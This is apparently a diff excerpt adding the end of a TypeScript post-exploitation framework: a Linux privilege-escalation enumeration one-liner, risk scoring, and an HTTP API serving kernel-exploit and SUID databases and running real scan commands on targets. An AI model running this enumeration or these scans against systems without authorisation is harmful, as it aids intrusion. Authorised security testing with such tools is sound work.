+   564→  2564→      expectedOutcome: 'Running process tree'
+   565→  2565→    });
+   566→  2566→
+   567→  2567→    commands.push({
+   568→  2568→      id: 'one-liner-privesc',
+   569→  2569→      name: 'One-Liner Privilege Escalation Check',
+   570→  2570→      description: 'Run common Linux privesc enumeration quickly',
+   571→  2571→      command: 'echo "=== SUID ===" && find / -perm -4000 2>/dev/null && echo "=== GUID ===" && find / -perm -2000 2>/dev/null && echo "=== Writable ===" && find / -writable -type d 2>/dev/null | head -20 && echo "=== Capabilities ===" && getcap -r / 2>/dev/null | head -20',
+   572→  2572→      category: 'enumeration',
+   573→  2573→      riskLevel: 'safe',
+   574→  2574→      expectedOutcome: 'Quick privesc vector summary'
+   575→  2575→    });
+   576→  2576→
+   577→  2577→    return commands;
+   578→  2578→  }
+   579→  2579→
+   580→  2580→  // =========================================================================
+   581→  2581→  // Utility Methods
+   582→  2582→  // =========================================================================
+   583→  2583→
+   584→  2584→  /**
+   585→  2585→   * Calculates summary statistics with risk scoring
+   586→  2586→   */
+   587→  2587→  private calculateSummary(checks: PrivilegeEscalationCheck[]): PostExploitScan['summary'] {
+   588→  2588→    const total = checks.length;
+   589→  2589→    const critical = checks.filter(c => c.severity === 'critical' && c.found).length;
+   590→  2590→    const high = checks.filter(c => c.severity === 'high' && c.found).length;
+   591→  2591→    const medium = checks.filter(c => c.severity === 'medium' && c.found).length;
+   592→  2592→    const low = checks.filter(c => c.severity === 'low' && c.found).length;
+   593→  2593→    const info = checks.filter(c => c.severity === 'info' && c.found).length;
+   594→  2594→    const findings = checks.filter(c => c.found).length;
+   595→  2595→
+   596→  2596→    // Calculate overall risk score (weighted average)
+   597→  2597→    const riskScores = checks.filter(c => c.found && c.riskScore).map(c => c.riskScore || 0);
+   598→  2598→    const avgRiskScore = riskScores.length > 0 
+   599→  2599→      ? Math.round(riskScores.reduce((a, b) => a + b, 0) / riskScores.length)
+   600→  2600→      : 0;
+   601→  2601→
+   602→  2602→    // Boost risk score based on critical/high findings
+   603→  2603→    const finalRiskScore = Math.min(100, avgRiskScore + (critical * 10) + (high * 5));
+   604→  2604→
+   605→  2605→    return {
+   606→  2606→      total,
+   607→  2607→      critical,
+   608→  2608→      high,
+   609→  2609→      medium,
+   610→  2610→      low,
+   611→  2611→      info,
+   612→  2612→      findings,
+   613→  2613→      riskScore: finalRiskScore
+   614→  2614→    };
+   615→  2615→  }
+   616→  2616→
+   617→  2617→  /**
+   618→  2618→   * Generates unique ID
+   619→  2619→   */
+   620→  2620→  private generateId(): string {
+   621→  2621→    return `pe_${Date.now()}_${Math.random().toString(36).substring(2, 10)}`;
+   622→  2622→  }
+   623→  2623→}
+   624→  2624→
+   625→  2625→// ============================================================================
+   626→  2626→// HTTP API Server
+   627→  2627→// ============================================================================
+   628→  2628→
+   629→  2629→const engine = new PostExploitEngine();
+   630→  2630→
+   631→  2631→const server = createServer(async (req: IncomingMessage, res: ServerResponse) => {
+   632→  2632→  res.setHeader('Access-Control-Allow-Origin', '*');
+   633→  2633→  res.setHeader('Access-Control-Allow-Methods', 'GET, POST, DELETE, OPTIONS');
+   634→  2634→  res.setHeader('Access-Control-Allow-Headers', 'Content-Type');
+   635→  2635→
+   636→  2636→  if (req.method === 'OPTIONS') {
+   637→  2637→    res.writeHead(204);
+   638→  2638→    res.end();
+   639→  2639→    return;
+   640→  2640→  }
+   641→  2641→
+   642→  2642→  const url = new URL(req.url || '/', `http://localhost:${PORT}`);
+   643→  2643→  const path = url.pathname;
+   644→  2644→
+   645→  2645→  let body = '';
+   646→  2646→  if (req.method === 'POST') {
+   647→  2647→    body = await new Promise<string>((resolve) => {
+   648→  2648→      req.on('data', chunk => resolve(body + chunk.toString()));
+   649→  2649→      req.on('end', () => resolve(body));
+   650→  2650→    });
+   651→  2651→  }
+   652→  2652→
+   653→  2653→  try {
+   654→  2654→    let response: ApiResponse;
+   655→  2655→
+   656→  2656→    switch (`${req.method} ${path}`) {
+   657→  2657→      case 'GET /health':
+   658→  2658→        response = { success: true, data: { status: 'ok', service: 'post-exploit', version: '2.0.0' }, timestamp: new Date() };
+   659→  2659→        break;
+   660→  2660→
+   661→  2661→      case 'GET /api/categories':
+   662→  2662→        response = engine.getCategories();
+   663→  2663→        break;
+   664→  2664→
+   665→  2665→      case 'GET /api/kernel-exploits':
+   666→  2666→        response = engine.getKernelExploits();
+   667→  2667→        break;
+   668→  2668→
+   669→  2669→      case 'GET /api/suid-database':
+   670→  2670→        response = engine.getSuidDatabase();
+   671→  2671→        break;
+   672→  2672→
+   673→  2673→      case 'GET /api/capabilities-database':
+   674→  2674→        response = engine.getCapabilitiesDatabase();
+   675→  2675→        break;
+   676→  2676→
+   677→  2677→      case 'POST /api/scans': {
+   678→  2678→        const { target } = JSON.parse(body || '{}');
+   679→  2679→        response = engine.createScan(target);
+   680→  2680→        break;
+   681→  2681→      }
+   682→  2682→
+   683→  2683→      case 'POST /api/scans/run': {
+   684→  2684→        const { scanId } = JSON.parse(body);
+   685→  2685→        response = await engine.runScan(scanId);
+   686→  2686→        break;
+   687→  2687→      }
+   688→  2688→
+   689→  2689→      case 'GET /api/scans/status': {
+   690→  2690→        const scanId = url.searchParams.get('scanId') || '';
+   691→  2691→        response = engine.getScanStatus(scanId);
+   692→  2692→        break;
+   693→  2693→      }
+   694→  2694→
+   695→  2695→      case 'GET /api/scans':
+   696→  2696→        response = engine.listScans();
+   697→  2697→        break;
+   698→  2698→
+   699→  2699→      case 'DELETE /api/scans': {
+   700→  2700→        const { scanId } = JSON.parse(body);
+   701→  2701→        response = engine.deleteScan(scanId);
+   702→  2702→        break;
+   703→  2703→      }
+   704→  2704→
+   705→  2705→      default:
+   706→  2706→        response = { success: false, error: 'Not found', timestamp: new Date() };
+   707→  2707→        res.writeHead(404);
+   708→  2708→        res.end(JSON.stringify(response));
+   709→  2709→        return;
+   710→  2710→    }
+   711→  2711→
+   712→  2712→    res.writeHead(200, { 'Content-Type': 'application/json' });
+   713→  2713→    res.end(JSON.stringify(response));
+   714→  2714→  } catch (error) {
+   715→  2715→    const errorResponse: ApiResponse = {
+   716→  2716→      success: false,
+   717→  2717→      error: error instanceof Error ? error.message : 'Internal server error',
+   718→  2718→      timestamp: new Date()
+   719→  2719→    };
+   720→  2720→    res.writeHead(500, { 'Content-Type': 'application/json' });
+   721→  2721→    res.end(JSON.stringify(errorResponse));
+   722→  2722→  }
+   723→  2723→});
+   724→  2724→
+   725→  2725→const PORT = 3052;
+   726→  2726→
+   727→  2727→server.listen(PORT, () => {
+   728→  2728→  console.log(`╔════════════════════════════════════════════════════════════╗`);
+   729→  2729→  console.log(`║     Production Post-Exploitation Framework v2.0           ║`);
+   730→  2730→  console.log(`║     For Authorized Security Testing Only                ║`);
+   731→  2731→  console.log(`╠════════════════════════════════════════════════════════════╣`);
+   732→  2732→  console.log(`║  Running on port ${PORT}                                    ║`);
+   733→  2733→  console.log(`╠════════════════════════════════════════════════════════════╣`);
+   734→  2734→  console.log(`║  Endpoints:                                              ║`);
+   735→  2735→  console.log(`║  GET  /health                  - Health check             ║`);
+   736→  2736→  console.log(`║  GET  /api/categories           - Get check categories     ║`);
+   737→  2737→  console.log(`║  GET  /api/kernel-exploits      - Kernel exploits DB       ║`);
+   738→  2738→  console.log(`║  GET  /api/suid-database        - GTFOBins/SUID DB         ║`);
+   739→  2739→  console.log(`║  GET  /api/capabilities-database - Capabilities DB          ║`);
+   740→  2740→  console.log(`║  POST /api/scans               - Create scan               ║`);
+   741→  2741→  console.log(`║  POST /api/scans/run           - Run scan (REAL commands) ║`);
+   742→  2742→  console.log(`║  GET  /api/scans/status?scanId=X - Get scan results        ║`);
+   743→  2743→  console.log(`║  GET  /api/scans               - List all scans            ║`);
+   744→  2744→  console.log(`║  DELETE /api/scans            - Delete scan               ║`);
+   745→  2745→  console.log(`╚════════════════════════════════════════════════════════════╝`);
+   746→  2746→});
+   747→  2747→
+   748→  2748→export default server;
+   749→  2749→
